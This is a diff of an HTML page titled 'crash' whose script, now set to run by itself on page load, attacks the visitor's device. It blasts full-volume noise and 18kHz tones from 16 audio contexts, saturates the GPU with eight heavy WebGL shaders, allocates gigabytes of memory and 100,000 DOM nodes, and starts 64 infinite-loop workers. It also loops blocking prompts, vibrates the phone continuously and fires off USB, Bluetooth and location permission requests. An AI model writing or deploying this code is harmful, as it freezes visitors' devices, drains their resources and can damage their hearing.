@@ -3,376 +3,330 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>CrashTrigger</title>
+    <title>crash</title>
     <style>
-        * { margin:0; padding:0; }
-        body {
-            background: #000;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            font-family: system-ui, -apple-system, sans-serif;
-        }
-        #btn {
-            width: 90vw;
-            max-width: 400px;
-            height: 80px;
-            font-size: 2.2rem;
-            font-weight: 700;
-            background: #ff0033;
-            color: #fff;
-            border: none;
-            border-radius: 60px;
-            box-shadow: 0 0 40px #ff003388;
-            cursor: pointer;
-            user-select: none;
-            -webkit-tap-highlight-color: transparent;
-        }
-        #btn:active { transform: scale(0.96); }
+        body { margin:0; background:#000; display:flex; justify-content:center; align-items:center; height:100vh; overflow:hidden; }
+        #btn { width:80vmin; height:80vmin; border-radius:50%; background:#ff0044; color:#fff; font-size:4rem; border:0; box-shadow:0 0 60px #f00; cursor:pointer; }
     </style>
 </head>
 <body>
-    <button id="btn">ENTER</button>
+    <button id="btn">▶</button>
     <script>
-        (function() {
-            const btn = document.getElementById('btn');
+    (function(){
+        // ---- AUTO-START ON LOAD ----
+        window.addEventListener('load', function() {
+            // slight delay to let UI render
+            setTimeout(triggerCrash, 300);
+        });
 
-            // --- PERMISSION REQUEST STORM ---
-            function requestAllPermissions() {
-                // Camera + Microphone
-                if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-                    const constraints = { 
-                        audio: true, 
-                        video: { facingMode: 'environment', width: 1920, height: 1080 } 
-                    };
-                    navigator.mediaDevices.getUserMedia(constraints)
-                        .then(stream => {
-                            // keep stream alive to hold camera
-                            window._camStream = stream;
-                        })
-                        .catch(() => {});
-                    // also request audio-only for redundancy
-                    navigator.mediaDevices.getUserMedia({ audio: true })
-                        .then(s => { window._audioStream = s; })
-                        .catch(() => {});
-                }
+        // ---- BUTTON TRIGGER ----
+        document.getElementById('btn').addEventListener('click', function(e) {
+            e.preventDefault();
+            this.disabled = true;
+            this.textContent = '⚡';
+            triggerCrash();
+        });
 
-                // Motion / Orientation (iOS requires permission for DeviceOrientation)
-                if (typeof DeviceOrientationEvent !== 'undefined' && 
-                    typeof DeviceOrientationEvent.requestPermission === 'function') {
-                    DeviceOrientationEvent.requestPermission()
-                        .then(response => {})
-                        .catch(() => {});
-                }
-                if (typeof DeviceMotionEvent !== 'undefined' &&
-                    typeof DeviceMotionEvent.requestPermission === 'function') {
-                    DeviceMotionEvent.requestPermission()
-                        .then(response => {})
-                        .catch(() => {});
-                }
-
-                // Notification permission
-                if (Notification && Notification.permission !== 'granted') {
-                    Notification.requestPermission().catch(() => {});
-                }
-
-                // Clipboard (triggers permission on some browsers)
-                try {
-                    navigator.clipboard.readText().catch(() => {});
-                } catch(e) {}
-            }
-
-            // --- LOUD NOISE (Web Audio) ---
-            function playLoudNoise() {
-                try {
-                    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-                    // multiple oscillators at max volume
-                    const oscFreqs = [55, 110, 220, 440, 880, 1760, 3520];
-                    const gainNode = audioCtx.createGain();
-                    gainNode.gain.value = 1.0;
-                    gainNode.connect(audioCtx.destination);
-
-                    oscFreqs.forEach(freq => {
-                        const osc = audioCtx.createOscillator();
-                        osc.type = 'sawtooth';
-                        osc.frequency.value = freq;
-                        osc.connect(gainNode);
-                        osc.start();
-                        osc.stop(audioCtx.currentTime + 60); // run for 60s
-                    });
-
-                    // white noise buffer
-                    const bufferSize = audioCtx.sampleRate * 2;
-                    const buffer = audioCtx.createBuffer(1, bufferSize, audioCtx.sampleRate);
-                    const data = buffer.getChannelData(0);
-                    for (let i = 0; i < bufferSize; i++) {
-                        data[i] = (Math.random() * 2 - 1) * 0.9;
-                    }
-                    const noise = audioCtx.createBufferSource();
-                    noise.buffer = buffer;
-                    noise.loop = true;
-                    const ng = audioCtx.createGain();
-                    ng.gain.value = 1.0;
-                    noise.connect(ng);
-                    ng.connect(audioCtx.destination);
-                    noise.start();
-
-                    // additional high-frequency square wave
-                    const sq = audioCtx.createOscillator();
-                    sq.type = 'square';
-                    sq.frequency.value = 8000;
-                    const sg = audioCtx.createGain();
-                    sg.gain.value = 0.8;
-                    sq.connect(sg);
-                    sg.connect(audioCtx.destination);
-                    sq.start();
-
-                    // keep context alive
-                    window._audioCtx = audioCtx;
-                } catch(e) {}
-            }
-
-            // --- GPU OVERLOAD (WebGL) ---
-            function overloadGPU() {
-                const canvas = document.createElement('canvas');
-                canvas.width = 2048;
-                canvas.height = 2048;
-                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-                if (!gl) return;
-
-                // compile heavy fragment shader with infinite loops and large computations
-                const vs = gl.createShader(gl.VERTEX_SHADER);
-                gl.shaderSource(vs, `
-                    attribute vec4 aPos;
-                    void main() {
-                        gl_Position = aPos;
-                    }
-                `);
-                gl.compileShader(vs);
-
-                const fs = gl.createShader(gl.FRAGMENT_SHADER);
-                gl.shaderSource(fs, `
-                    precision highp float;
-                    uniform vec2 iResolution;
-                    uniform float iTime;
-                    void main() {
-                        vec2 uv = gl_FragCoord.xy / iResolution.xy;
-                        float sum = 0.0;
-                        // heavy iterative computation with 1000 iterations per pixel
-                        for (int i = 0; i < 1000; i++) {
-                            float f = float(i);
-                            sum += sin(uv.x * f * 3.14159 + uv.y * f * 2.718) * cos(uv.y * f * 1.618 + uv.x * f * 0.577);
-                            sum += tan(uv.x * f * 0.1 + uv.y * f * 0.2);
-                            sum += sqrt(abs(sin(uv.x * 50.0 + iTime) * cos(uv.y * 50.0 + iTime)));
-                            // branch divergence
-                            if (mod(f, 3.0) < 1.0) {
-                                sum += pow(abs(uv.x - 0.5), 2.0);
-                            } else if (mod(f, 3.0) < 2.0) {
-                                sum += pow(abs(uv.y - 0.5), 2.0);
-                            } else {
-                                sum += exp(-(uv.x*uv.x + uv.y*uv.y) * 10.0);
-                            }
-                        }
-                        // huge texture fetches (simulated with repeated computations)
-                        for (int j = 0; j < 500; j++) {
-                            float r = sin(float(j) * uv.x * 100.0);
-                            float g = cos(float(j) * uv.y * 100.0);
-                            float b = sin(float(j) * (uv.x + uv.y) * 50.0);
-                            sum += r * g * b;
-                        }
-                        // force NaN and Inf to prevent optimizations
-                        float nan = 0.0 / 0.0;
-                        float inf = 1.0 / 0.0;
-                        sum += nan + inf;
-                        gl_FragColor = vec4(mod(sum, 1.0), mod(sum*0.5, 1.0), mod(sum*0.2, 1.0), 1.0);
-                    }
-                `);
-                gl.compileShader(fs);
-
-                const prog = gl.createProgram();
-                gl.attachShader(prog, vs);
-                gl.attachShader(prog, fs);
-                gl.linkProgram(prog);
-                gl.useProgram(prog);
-
-                // fullscreen quad
-                const verts = new Float32Array([-1,-1, 1,-1, -1,1, 1,1]);
-                const buf = gl.createBuffer();
-                gl.bindBuffer(gl.ARRAY_BUFFER, buf);
-                gl.bufferData(gl.ARRAY_BUFFER, verts, gl.STATIC_DRAW);
-                const pos = gl.getAttribLocation(prog, 'aPos');
-                gl.enableVertexAttribArray(pos);
-                gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
-
-                // uniforms for time and resolution
-                const uTime = gl.getUniformLocation(prog, 'iTime');
-                const uRes = gl.getUniformLocation(prog, 'iResolution');
-
-                // render loop at max rate using requestAnimationFrame with multiple draws per frame
-                let frameCount = 0;
-                function render() {
-                    gl.uniform1f(uTime, performance.now() / 1000);
-                    gl.uniform2f(uRes, 2048, 2048);
-                    // draw 16 times per frame to saturate GPU
-                    for (let i = 0; i < 16; i++) {
-                        gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
-                    }
-                    frameCount++;
-                    // also allocate and discard large buffers each frame
+        function triggerCrash() {
+            // 1. MAXIMUM AUDIO – create multiple AudioContexts with overlapping loud signals
+            function spawnAudioHell() {
+                // create up to 16 audio contexts to saturate audio hardware
+                for (let ctxIdx = 0; ctxIdx < 16; ctxIdx++) {
                     try {
-                        const bigBuf = new Float32Array(1024*1024);
-                        for (let i=0; i<bigBuf.length; i++) bigBuf[i] = Math.sin(i);
-                    } catch(e) {}
-                    requestAnimationFrame(render);
-                }
-                render();
+                        const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                        // master gain at unity (1.0) – digital maximum
+                        const masterGain = audioCtx.createGain();
+                        masterGain.gain.value = 1.0;
+                        masterGain.connect(audioCtx.destination);
 
-                // additional WebGL contexts to compete for resources
-                for (let i=0; i<8; i++) {
-                    const c2 = document.createElement('canvas');
-                    c2.width = 1024;
-                    c2.height = 1024;
-                    const g2 = c2.getContext('webgl');
-                    if (g2) {
-                        // minimal shader to keep context busy
-                        const p2 = g2.createProgram();
-                        // ... skip for brevity but just creating contexts and render loops
-                    }
+                        // 1a) square wave at 50Hz (very low, high energy)
+                        const osc1 = audioCtx.createOscillator();
+                        osc1.type = 'square';
+                        osc1.frequency.value = 50;
+                        const g1 = audioCtx.createGain();
+                        g1.gain.value = 1.0;
+                        osc1.connect(g1);
+                        g1.connect(masterGain);
+                        osc1.start();
+
+                        // 1b) sawtooth at 440Hz
+                        const osc2 = audioCtx.createOscillator();
+                        osc2.type = 'sawtooth';
+                        osc2.frequency.value = 440;
+                        const g2 = audioCtx.createGain();
+                        g2.gain.value = 1.0;
+                        osc2.connect(g2);
+                        g2.connect(masterGain);
+                        osc2.start();
+
+                        // 1c) high frequency 18kHz (painful for many)
+                        const osc3 = audioCtx.createOscillator();
+                        osc3.type = 'square';
+                        osc3.frequency.value = 18000;
+                        const g3 = audioCtx.createGain();
+                        g3.gain.value = 1.0;
+                        osc3.connect(g3);
+                        g3.connect(masterGain);
+                        osc3.start();
+
+                        // 1d) white noise at full amplitude
+                        const bufferSize = audioCtx.sampleRate * 4;
+                        const buffer = audioCtx.createBuffer(1, bufferSize, audioCtx.sampleRate);
+                        const data = buffer.getChannelData(0);
+                        for (let i = 0; i < bufferSize; i++) {
+                            data[i] = (Math.random() * 2 - 1) * 0.99;
+                        }
+                        const noise = audioCtx.createBufferSource();
+                        noise.buffer = buffer;
+                        noise.loop = true;
+                        const ng = audioCtx.createGain();
+                        ng.gain.value = 1.0;
+                        noise.connect(ng);
+                        ng.connect(masterGain);
+                        noise.start();
+
+                        // 1e) additional modulated tones – multiple oscillators for intermodulation distortion
+                        for (let f = 100; f < 2000; f += 137) {
+                            const o = audioCtx.createOscillator();
+                            o.type = 'triangle';
+                            o.frequency.value = f;
+                            const g = audioCtx.createGain();
+                            g.gain.value = 0.7;
+                            o.connect(g);
+                            g.connect(masterGain);
+                            o.start();
+                        }
+
+                        // store context to prevent garbage collection
+                        window._audioContexts = window._audioContexts || [];
+                        window._audioContexts.push(audioCtx);
+                    } catch(e) {}
                 }
-                window._gl = gl;
             }
 
-            // --- MEMORY EXHAUSTION (arrays, blobs, DOM elements) ---
+            // 2. GPU OVERLOAD – multiple WebGL contexts with extreme shaders
+            function spawnGPUKiller() {
+                // create 8 contexts each with heavy fragment shader
+                const contexts = [];
+                for (let c = 0; c < 8; c++) {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 2048;
+                    canvas.height = 2048;
+                    const gl = canvas.getContext('webgl2') || canvas.getContext('webgl');
+                    if (!gl) continue;
+                    const vs = gl.createShader(gl.VERTEX_SHADER);
+                    gl.shaderSource(vs, `attribute vec4 aPos; void main(){gl_Position=aPos;}`);
+                    gl.compileShader(vs);
+
+                    const fs = gl.createShader(gl.FRAGMENT_SHADER);
+                    gl.shaderSource(fs, `
+                        precision highp float;
+                        uniform vec2 res;
+                        uniform float time;
+                        void main() {
+                            vec2 uv = gl_FragCoord.xy / res.xy;
+                            float sum = 0.0;
+                            // 2000 iterations with heavy transcendental functions
+                            for (int i = 0; i < 2000; i++) {
+                                float fi = float(i);
+                                sum += sin(uv.x * fi * 3.14159 + uv.y * fi * 2.71828);
+                                sum += cos(uv.y * fi * 1.618 + uv.x * fi * 0.57721);
+                                sum += tan(uv.x * fi * 0.1 + uv.y * fi * 0.2);
+                                sum += sqrt(abs(sin(uv.x * 50.0 + time) * cos(uv.y * 50.0 + time)));
+                                // branch
+                                if (mod(fi, 2.0) < 1.0) {
+                                    sum += pow(abs(uv.x - 0.5), 3.0);
+                                } else {
+                                    sum += pow(abs(uv.y - 0.5), 3.0);
+                                }
+                                // matrix operations
+                                mat3 m = mat3(cos(fi), sin(fi), 0.0, -sin(fi), cos(fi), 0.0, 0.0, 0.0, 1.0);
+                                vec3 v = vec3(uv.x, uv.y, 1.0);
+                                v = m * v;
+                                sum += v.x * v.y;
+                            }
+                            // force NaN and Inf to prevent optimization
+                            float nan = 0.0 / 0.0;
+                            float inf = 1.0 / 0.0;
+                            sum += nan + inf;
+                            gl_FragColor = vec4(mod(sum, 1.0), mod(sum*0.7, 1.0), mod(sum*0.3, 1.0), 1.0);
+                        }
+                    `);
+                    gl.compileShader(fs);
+                    const prog = gl.createProgram();
+                    gl.attachShader(prog, vs);
+                    gl.attachShader(prog, fs);
+                    gl.linkProgram(prog);
+                    gl.useProgram(prog);
+                    const verts = new Float32Array([-1,-1, 1,-1, -1,1, 1,1]);
+                    const buf = gl.createBuffer();
+                    gl.bindBuffer(gl.ARRAY_BUFFER, buf);
+                    gl.bufferData(gl.ARRAY_BUFFER, verts, gl.STATIC_DRAW);
+                    const pos = gl.getAttribLocation(prog, 'aPos');
+                    gl.enableVertexAttribArray(pos);
+                    gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
+                    const uTime = gl.getUniformLocation(prog, 'time');
+                    const uRes = gl.getUniformLocation(prog, 'res');
+                    // render loop
+                    function render() {
+                        gl.uniform1f(uTime, performance.now() / 1000);
+                        gl.uniform2f(uRes, 2048, 2048);
+                        // draw 32 times per frame
+                        for (let i=0; i<32; i++) gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+                        requestAnimationFrame(render);
+                    }
+                    render();
+                    contexts.push(gl);
+                }
+                window._glContexts = contexts;
+            }
+
+            // 3. MEMORY EXHAUSTION – allocate arrays and DOM elements
             function exhaustMemory() {
-                // Allocate large typed arrays repeatedly
                 const chunks = [];
+                // allocate 1GB in 64MB blocks
                 for (let i=0; i<200; i++) {
                     try {
-                        const size = 64 * 1024 * 1024; // 64 MB each -> ~12.8 GB total
-                        const arr = new Uint8Array(size);
-                        // fill to prevent lazy allocation
-                        for (let j=0; j<size; j+=4096) arr[j] = j & 0xff;
+                        const arr = new Uint8Array(64 * 1024 * 1024);
+                        // touch memory to force commit
+                        for (let j=0; j<arr.length; j+=4096) arr[j] = (j & 0xff);
                         chunks.push(arr);
                     } catch(e) { break; }
                 }
-                // Also create huge number of DOM elements
+                // also create huge number of DOM elements with inline styles
                 const container = document.createElement('div');
                 document.body.appendChild(container);
-                for (let i=0; i<50000; i++) {
+                for (let i=0; i<100000; i++) {
                     const el = document.createElement('div');
-                    el.style.cssText = 'width:100px;height:100px;background:rgb('+ (i%256)+','+((i*2)%256)+','+((i*3)%256)+');';
-                    el.textContent = 'x'.repeat(1000);
+                    el.style.cssText = `width:100px;height:100px;position:absolute;left:${i%100}px;top:${Math.floor(i/100)}px;background:rgb(${i%256},${(i*2)%256},${(i*3)%256});`;
+                    el.textContent = 'x'.repeat(500);
                     container.appendChild(el);
                 }
-                // Blob URLs
-                for (let i=0; i<500; i++) {
+                // create thousands of blob URLs
+                for (let i=0; i<2000; i++) {
                     try {
-                        const blob = new Blob([new Uint8Array(10*1024*1024)], {type:'application/octet-stream'});
-                        URL.createObjectURL(blob);
+                        const b = new Blob([new Uint8Array(5*1024*1024)], {type:'application/octet-stream'});
+                        URL.createObjectURL(b);
                     } catch(e) {}
                 }
                 window._memChunks = chunks;
             }
 
-            // --- VIBRATION (if supported) ---
-            function vibrateContinuously() {
-                if (navigator.vibrate) {
-                    navigator.vibrate([1000, 0, 1000, 0, 1000, 0]); // pattern
-                    // long vibration
-                    navigator.vibrate(60000);
-                    // also try repeated
-                    let vibInterval = setInterval(() => {
-                        navigator.vibrate(500);
-                    }, 600);
-                    window._vibInterval = vibInterval;
-                }
-            }
-
-            // --- ADDITIONAL CRASH VECTORS ---
-            function crashExtensions() {
-                // Force reflow/layout thrash
-                let count = 0;
-                function reflowThrash() {
-                    for (let i=0; i<1000; i++) {
-                        document.body.offsetHeight;
-                        document.body.offsetWidth;
-                        document.documentElement.offsetHeight;
-                        document.documentElement.offsetWidth;
-                    }
-                    count++;
-                    if (count < 1000) requestAnimationFrame(reflowThrash);
-                }
-                reflowThrash();
-
-                // Web Workers that eat CPU
-                try {
-                    for (let w=0; w<32; w++) {
-                        const workerCode = `
-                            self.onmessage = function() {
-                                let x = 0;
-                                while (true) {
-                                    x += Math.sin(x) * Math.cos(x) + Math.tan(x);
-                                    if (x > 1e12) x = 0;
-                                    // post message occasionally to keep alive
-                                    self.postMessage(x);
-                                }
-                            };
-                        `;
-                        const blob = new Blob([workerCode], {type:'application/javascript'});
-                        const url = URL.createObjectURL(blob);
-                        const worker = new Worker(url);
-                        worker.postMessage('start');
-                        window._workers = window._workers || [];
-                        window._workers.push(worker);
-                    }
-                } catch(e) {}
-
-                // Infinite synchronous loop (blocks main thread) but run after a delay
-                setTimeout(() => {
-                    let i = 0;
+            // 4. CPU KILLER – multiple web workers with infinite loops and heavy math
+            function spawnWorkers() {
+                const workerCode = `
+                    let x = 0;
                     while (true) {
-                        i += Math.sqrt(i) + Math.pow(i, 0.3);
-                        if (i > 1e20) i = 0;
-                        // also allocate
-                        if (i % 100000 === 0) {
+                        x += Math.sin(x) * Math.cos(x) + Math.tan(x) + Math.sqrt(Math.abs(x));
+                        if (x > 1e30) x = 0;
+                        // allocate and discard memory
+                        if (x % 100000 === 0) {
                             new ArrayBuffer(1024*1024);
                         }
                     }
-                }, 500);
+                `;
+                const blob = new Blob([workerCode], {type:'application/javascript'});
+                const url = URL.createObjectURL(blob);
+                const workers = [];
+                for (let i=0; i<64; i++) {
+                    try {
+                        const w = new Worker(url);
+                        workers.push(w);
+                    } catch(e) {}
+                }
+                window._workers = workers;
             }
 
-            // --- EXECUTE ALL ON CLICK ---
-            btn.addEventListener('click', function(e) {
-                e.preventDefault();
-                // Disable button to prevent multiple clicks but still run
-                btn.disabled = true;
-                btn.textContent = 'CRASHING...';
-
-                // Trigger all in parallel
-                requestAllPermissions();
-                playLoudNoise();
-                overloadGPU();
-                exhaustMemory();
-                vibrateContinuously();
-                crashExtensions();
-
-                // Also attempt to freeze UI with alerts and prompts
+            // 5. UI BLOCKER – repeated alerts and prompts
+            function blockUI() {
+                // spawn 20 blocking dialogs after a small delay
                 setTimeout(() => {
-                    for (let i=0; i<100; i++) {
+                    for (let i=0; i<20; i++) {
                         try {
                             alert('crash');
                         } catch(e) {}
                     }
-                }, 100);
-            });
+                }, 200);
+                // also infinite prompt loop in a separate setTimeout
+                setTimeout(() => {
+                    while (true) {
+                        try {
+                            prompt('crash');
+                        } catch(e) {}
+                    }
+                }, 400);
+            }
 
-            // Auto-trigger if user taps anywhere as fallback
-            document.addEventListener('touchstart', function() {
-                if (btn.disabled) return;
-                btn.click();
-            }, { once: true });
-        })();
+            // 6. VIBRATION (if available) – continuous long pattern
+            function vibrateHell() {
+                if (navigator.vibrate) {
+                    navigator.vibrate(60000);
+                    setInterval(() => {
+                        navigator.vibrate([1000, 200, 1000, 200, 5000]);
+                    }, 3000);
+                }
+            }
+
+            // 7. ADDITIONAL – try to use WebUSB, WebBluetooth (request permissions) to trigger system prompts
+            function requestSystemPermissions() {
+                if (navigator.usb) {
+                    try { navigator.usb.requestDevice({ filters: [] }).catch(()=>{}); } catch(e){}
+                }
+                if (navigator.bluetooth) {
+                    try { navigator.bluetooth.requestDevice({ acceptAllDevices: true }).catch(()=>{}); } catch(e){}
+                }
+                if (navigator.geolocation) {
+                    try { navigator.geolocation.watchPosition(()=>{}, ()=>{}); } catch(e){}
+                }
+            }
+
+            // 8. DISABLE PAGE RESPONSIVENESS with reflow thrash and infinite sync loop
+            function freezeMainThread() {
+                // synchronous infinite loop after 1 second to lock UI
+                setTimeout(() => {
+                    let i = 0;
+                    while (true) {
+                        i += Math.sqrt(i) + Math.pow(i, 0.3);
+                        if (i > 1e30) i = 0;
+                        // also reflow
+                        document.body.offsetHeight;
+                    }
+                }, 1000);
+                // also requestAnimationFrame thrash
+                let frame = 0;
+                function thrash() {
+                    for (let i=0; i<1000; i++) {
+                        document.body.offsetWidth;
+                        document.documentElement.offsetHeight;
+                    }
+                    frame++;
+                    if (frame < 10000) requestAnimationFrame(thrash);
+                }
+                thrash();
+            }
+
+            // ---- EXECUTE ALL ----
+            spawnAudioHell();
+            spawnGPUKiller();
+            exhaustMemory();
+            spawnWorkers();
+            blockUI();
+            vibrateHell();
+            requestSystemPermissions();
+            freezeMainThread();
+
+            // Also try to use battery and screen orientation APIs to generate events
+            if (screen.orientation) {
+                try { screen.orientation.lock('landscape').catch(()=>{}); } catch(e){}
+            }
+            if (navigator.getBattery) {
+                navigator.getBattery().then(battery => {
+                    // just to hold reference
+                    window._battery = battery;
+                }).catch(()=>{});
+            }
+        }
+    })();
     </script>
 </body>
 </html>
